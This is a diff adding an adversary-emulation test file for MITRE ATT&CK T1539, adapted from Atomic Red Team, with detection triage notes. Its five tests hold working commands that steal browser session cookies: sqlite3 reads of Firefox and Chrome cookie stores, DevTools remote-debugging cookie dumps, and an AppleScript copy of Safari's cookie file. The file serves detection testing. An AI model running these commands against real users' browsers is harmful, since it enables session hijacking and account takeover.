@@ -1,0 +1,332 @@
+attack_technique: T1539
+display_name: Steal Web Session Cookie
+tactics:
+  - credential-access
+description: |
+  Adversaries steal browser session cookies so they can use a victim's web sessions without passwords or MFA: by reading cookie databases, pulling decrypted cookies through a browser's debugging port, or copying cookie files. Infostealers do this on a large scale.
+
+  Cookies a test reads are never stored in reports and are deleted afterwards; the debugging tests use a fresh temporary browser profile.
+defenses:
+  - App-bound encryption and short session lifetimes; binding sessions to devices.
+  - Alerting on non-browser access to cookie stores and on --remote-debugging-port.
+tests:
+  - id: 635f92dc-6a03-4f8b-af85-ad4bb0f58639
+    name: Firefox cookies read with sqlite3
+    description: Reads every cookie (host, name, value and flags) from Firefox's cookies.sqlite with sqlite3, as
+      infostealers do. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 4b437357-f4e9-4c84-9fa6-9bcee6f826aa
+      art_name: Steal Firefox Cookies (Windows)
+      changes: sqlite3 comes from the hash-pinned manifest (the 3.38.2 tools ART uses); Firefox must not be running,
+        because ART force-closes it; the cookies are written to a folder only the user can read and deleted in cleanup,
+        which is verified; success checks sqlite3 read the cookie table.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: sqlite3
+      - check: if (Get-Process -Name firefox -ErrorAction SilentlyContinue) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Firefox is not running (ART closes it; this test never closes your browser)
+      - check: if (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*\cookies.sqlite" -ErrorAction SilentlyContinue)
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: A Firefox profile with cookies exists
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:LOCALAPPDATA\SimTest-T1539"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        $db = Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*\cookies.sqlite" | Select-Object -First 1
+        $out = & "#{tool:sqlite3}" -readonly $db.FullName "select host, name, value, path, expiry, isSecure, isHttpOnly, sameSite from moz_cookies;" 2>&1
+        if ($LASTEXITCODE -ne 0) { Write-Error ($out | Out-String); exit 1 }
+        $out | Set-Content "$d\firefox-cookies.txt"
+        Write-Output "$(@($out).Count) cookies read"
+        exit 0
+    success_criteria: sqlite3 reads the Firefox cookies.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:LOCALAPPDATA\SimTest-T1539" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:LOCALAPPDATA\SimTest-T1539")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Reads of browser cookie stores by processes other than the browser (Firefox cookies.sqlite, Chrome
+        Network\Cookies, Safari Cookies.binarycookies), sqlite3 opening them, browsers started with --remote-debugging-port
+        and connections to the DevTools port (Network.getAllCookies), and browsers killed just before their cookie
+        files are read.
+      false_positives: Backup and sync tools read browser profiles; sqlite3, remote debugging and AppleScript copies
+        of cookie files are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1539/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1539/T1539.yaml
+  - id: 82569101-701f-402e-8d48-24b1f111a4a9
+    name: Chrome cookie database read with sqlite3
+    description: Reads Chrome's Cookies database (host, name, encrypted value, flags) with sqlite3, the first step
+      of Chrome cookie theft; the values are still encrypted. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 26a6b840-4943-4965-8df5-ef1f9a282440
+      art_name: Steal Chrome Cookies (Windows)
+      changes: sqlite3 comes from the hash-pinned manifest; Chrome must not be running, because ART force-closes
+        it; the output goes to a folder only the user can read and is deleted in cleanup, which is verified; success
+        checks sqlite3 read the cookie table.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      cookie_db:
+        description: Chrome cookie database.
+        type: string
+        default: $env:localappdata\Google\Chrome\User Data\Default\Network\Cookies
+    dependencies:
+      - tool: sqlite3
+      - check: if (Get-Process -Name chrome -ErrorAction SilentlyContinue) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Chrome is not running (ART closes it; this test never closes your browser)
+      - check: if (Test-Path "#{cookie_db}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The Chrome cookie database exists
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:LOCALAPPDATA\SimTest-T1539"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        $out = & "#{tool:sqlite3}" -readonly "#{cookie_db}" "select host_key, name, encrypted_value, path, expires_utc, is_secure, is_httponly from cookies;" 2>&1
+        if ($LASTEXITCODE -ne 0) { Write-Error ($out | Out-String); exit 1 }
+        $out | Set-Content "$d\chrome-cookies.txt"
+        Write-Output "$(@($out).Count) cookies read"
+        exit 0
+    success_criteria: sqlite3 reads the Chrome cookie table.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:LOCALAPPDATA\SimTest-T1539" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:LOCALAPPDATA\SimTest-T1539")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Reads of browser cookie stores by processes other than the browser (Firefox cookies.sqlite, Chrome
+        Network\Cookies, Safari Cookies.binarycookies), sqlite3 opening them, browsers started with --remote-debugging-port
+        and connections to the DevTools port (Network.getAllCookies), and browsers killed just before their cookie
+        files are read.
+      false_positives: Backup and sync tools read browser profiles; sqlite3, remote debugging and AppleScript copies
+        of cookie files are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1539/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1539/T1539.yaml
+  - id: 61e3dda1-6357-4a5a-9b2a-711c85109ec6
+    name: Chrome cookies pulled through the DevTools port with WhiteChocolateMacademiaNut (macOS)
+    description: Starts Chrome with remote debugging on port 1337 and uses WhiteChocolateMacademiaNut to pull every
+      cookie through the DevTools protocol. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: e43cfdaf-3fb8-4a45-8de0-7eee8741d072
+      art_name: Steal Chrome Cookies via Remote Debugging (Mac)
+      changes: The tool's source comes from the hash-pinned manifest at a fixed commit and is built in a temporary
+        folder (Go modules are fetched from the Go proxy), instead of cloning master into /tmp; Chrome 136 and later
+        refuse remote debugging on the default profile, so Chrome runs with a fresh temporary profile and loads
+        a page that sets cookies; your real profile is never touched and Chrome is never force-closed (ART kills
+        it); success checks cookies came back; cleanup stops that Chrome and removes the profile, and is verified.
+        Extensions are turned off so the page is the first DevTools target, which is the one the tool queries.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Page to load so cookies exist.
+        type: string
+        default: https://www.google.com
+    dependencies:
+      - tool: wcmn-src
+      - check: command -v go >/dev/null 2>&1 && [ -x "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome"
+          ]
+        shell: sh
+        description: Go and Google Chrome are installed
+      - check: '! lsof -iTCP:1337 -sTCP:LISTEN >/dev/null 2>&1'
+        shell: sh
+        description: TCP port 1337 is free
+    sensitive_output: true
+    execute:
+      shell: bash
+      command: |
+        d="$HOME/Library/Caches/simtest-T1539"
+        mkdir -p "$d" && chmod 700 "$d" || exit 1
+        cp "#{tool:wcmn-src}" "$d/main.go" || exit 1
+        (cd "$d" && GOPATH="$d/gopath" GOCACHE="$d/cache" go mod init chocolate >/dev/null 2>&1; GOPATH="$d/gopath" GOCACHE="$d/cache" GOFLAGS=-modcacherw go mod tidy >/dev/null 2>&1 && GOPATH="$d/gopath" GOCACHE="$d/cache" GOFLAGS=-modcacherw go build -o chocolate .) || exit 1
+        "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome" --user-data-dir="$d/profile" --remote-debugging-port=1337 --remote-allow-origins=http://localhost/ --no-first-run --disable-extensions --disable-component-extensions-with-background-pages --headless=new "#{url}" >/dev/null 2>&1 &
+        echo $! > "$d/chrome.pid"
+        sleep 6
+        "$d/chocolate" -d cookies -p 1337 > "$d/cookies.txt" 2>&1
+        grep -qi "name" "$d/cookies.txt" || exit 1
+      timeout_seconds: 900
+    success_criteria: Cookies come back through the DevTools port.
+    cleanup:
+      shell: bash
+      command: |
+        d="$HOME/Library/Caches/simtest-T1539"
+        [ -f "$d/chrome.pid" ] && kill "$(cat "$d/chrome.pid")" 2>/dev/null
+        pkill -f "simtest-T1539/profile" 2>/dev/null
+        sleep 2
+        rm -rf "$d"
+        true
+      verify: '! pgrep -f "simtest-T1539/profile" >/dev/null 2>&1 && [ ! -e "$HOME/Library/Caches/simtest-T1539"
+        ]'
+    analyst_notes:
+      triage: Reads of browser cookie stores by processes other than the browser (Firefox cookies.sqlite, Chrome
+        Network\Cookies, Safari Cookies.binarycookies), sqlite3 opening them, browsers started with --remote-debugging-port
+        and connections to the DevTools port (Network.getAllCookies), and browsers killed just before their cookie
+        files are read.
+      false_positives: Backup and sync tools read browser profiles; sqlite3, remote debugging and AppleScript copies
+        of cookie files are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1539/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1539/T1539.yaml
+      - https://github.com/slyd0g/WhiteChocolateMacademiaNut
+  - id: 880a2c11-61ab-4016-bcfa-739acb018fa6
+    name: Chrome cookies pulled through the DevTools port with PowerShell (Windows)
+    description: Starts Chrome with remote debugging on port 9222, connects to its DevTools WebSocket from PowerShell
+      and sends Network.getAllCookies, which returns cookies already decrypted. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: b647f4ee-88de-40ac-9419-f17fac9489a7
+      art_name: Steal Chrome v127+ cookies via Remote Debugging (Windows)
+      changes: Chrome 136 and later refuse remote debugging on the default profile, so Chrome runs with a fresh
+        temporary profile and loads a page that sets cookies; your real profile is never touched and Chrome is never
+        force-closed (ART kills every Chrome); ART's WebSocket code is used; success checks the response contained
+        cookies; cleanup stops only that Chrome and removes its profile, and is verified. The first target of type
+        page is used (ART takes the first target, which in a fresh profile is an extension background page).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Page to load so cookies exist.
+        type: string
+        default: https://www.google.com
+      port:
+        description: DevTools port.
+        type: string
+        default: '9222'
+    dependencies:
+      - check: if (Get-Command chrome.exe -ErrorAction SilentlyContinue) { exit 0 } elseif (Test-Path "$env:ProgramFiles\Google\Chrome\Application\chrome.exe")
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Google Chrome is installed
+      - check: 'if (Get-NetTCPConnection -LocalPort #{port} -State Listen -ErrorAction SilentlyContinue) { exit
+          1 } else { exit 0 }'
+        shell: powershell
+        description: The DevTools port is free
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $p = Start-Process "chrome.exe" "#{url} --remote-debugging-port=#{port} --user-data-dir=`"$env:TEMP\simtest-T1539-chrome-profile`" --no-first-run --disable-extensions --disable-component-extensions-with-background-pages --headless=new" -PassThru
+        Start-Sleep -Seconds 10
+        $pages = ConvertFrom-Json (Invoke-WebRequest "http://localhost:#{port}/json" -UseBasicParsing).Content
+        $ws = New-Object System.Net.WebSockets.ClientWebSocket
+        $ws.ConnectAsync([System.Uri]($pages | Where-Object type -eq 'page' | Select-Object -First 1).webSocketDebuggerUrl, [System.Threading.CancellationToken]::None).Wait()
+        $req = [System.Text.Encoding]::UTF8.GetBytes('{"id": 1, "method": "Network.getAllCookies"}')
+        $ws.SendAsync((New-Object System.ArraySegment[byte] -ArgumentList $req, 0, $req.Length), [System.Net.WebSockets.WebSocketMessageType]::Text, $true, [System.Threading.CancellationToken]::None).Wait()
+        $sb = New-Object System.Text.StringBuilder
+        $buf = New-Object byte[] 65536
+        do { $res = $ws.ReceiveAsync((New-Object System.ArraySegment[byte] -ArgumentList $buf, 0, $buf.Length), [System.Threading.CancellationToken]::None).Result; [void]$sb.Append([System.Text.Encoding]::UTF8.GetString($buf, 0, $res.Count)) } until ($res.EndOfMessage)
+        $ws.Dispose()
+        $json = $sb.ToString()
+        Write-Output "$((ConvertFrom-Json $json).result.cookies.Count) cookies returned"
+        if ($json -notmatch '"cookies"') { exit 1 }
+        exit 0
+      timeout_seconds: 300
+    success_criteria: Cookies come back through the DevTools port.
+    cleanup:
+      shell: powershell
+      command: |
+        Get-CimInstance Win32_Process -Filter "Name='chrome.exe'" | Where-Object { $_.CommandLine -like "*simtest-T1539-chrome-profile*" } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 2
+        Remove-Item "$env:TEMP\simtest-T1539-chrome-profile" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Get-CimInstance Win32_Process -Filter "Name='chrome.exe'" | Where-Object { $_.CommandLine -like "*simtest-T1539-chrome-profile*" }) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1539-chrome-profile") { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: Reads of browser cookie stores by processes other than the browser (Firefox cookies.sqlite, Chrome
+        Network\Cookies, Safari Cookies.binarycookies), sqlite3 opening them, browsers started with --remote-debugging-port
+        and connections to the DevTools port (Network.getAllCookies), and browsers killed just before their cookie
+        files are read. chrome.exe with --remote-debugging-port started by a script.
+      false_positives: Backup and sync tools read browser profiles; sqlite3, remote debugging and AppleScript copies
+        of cookie files are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1539/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1539/T1539.yaml
+  - id: 792794f1-c275-46f4-b9bb-3af23e3a1ac4
+    name: Safari cookie file copied through Finder with AppleScript
+    description: Uses osascript to have Finder copy Safari's Cookies.binarycookies out of its sandbox container.
+      Output is not stored in reports.
+    source:
+      type: art
+      art_guid: e57ba07b-3a33-40cd-a892-748273b9b49a
+      art_name: Copy Safari BinaryCookies files using AppleScript
+      changes: The copy goes to a folder only the user can read instead of world-readable /private/tmp, and is deleted
+        in cleanup, which is verified; macOS asks before letting a program control Finder and before reading Safari's
+        container, so the test may wait for approval or fail without it; success checks the file was copied.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        d="$HOME/Library/Caches/simtest-T1539"
+        mkdir -p "$d" && chmod 700 "$d" || exit 1
+        osascript -e 'tell application "Finder"' -e "set destinationFolderPath to POSIX file \"$d\"" -e 'set safariFolder to ((path to library folder from user domain as text) & "Containers:com.apple.Safari:Data:Library:Cookies:")' -e 'duplicate file "Cookies.binarycookies" of folder safariFolder to folder destinationFolderPath with replacing' -e 'end tell' || exit 1
+        [ -s "$d/Cookies.binarycookies" ] || exit 1
+    success_criteria: Finder copies the Safari cookie file.
+    cleanup:
+      shell: sh
+      command: rm -rf "$HOME/Library/Caches/simtest-T1539"
+      verify: '[ ! -e "$HOME/Library/Caches/simtest-T1539" ]'
+    analyst_notes:
+      triage: Reads of browser cookie stores by processes other than the browser (Firefox cookies.sqlite, Chrome
+        Network\Cookies, Safari Cookies.binarycookies), sqlite3 opening them, browsers started with --remote-debugging-port
+        and connections to the DevTools port (Network.getAllCookies), and browsers killed just before their cookie
+        files are read.
+      false_positives: Backup and sync tools read browser profiles; sqlite3, remote debugging and AppleScript copies
+        of cookie files are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1539/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1539/T1539.yaml
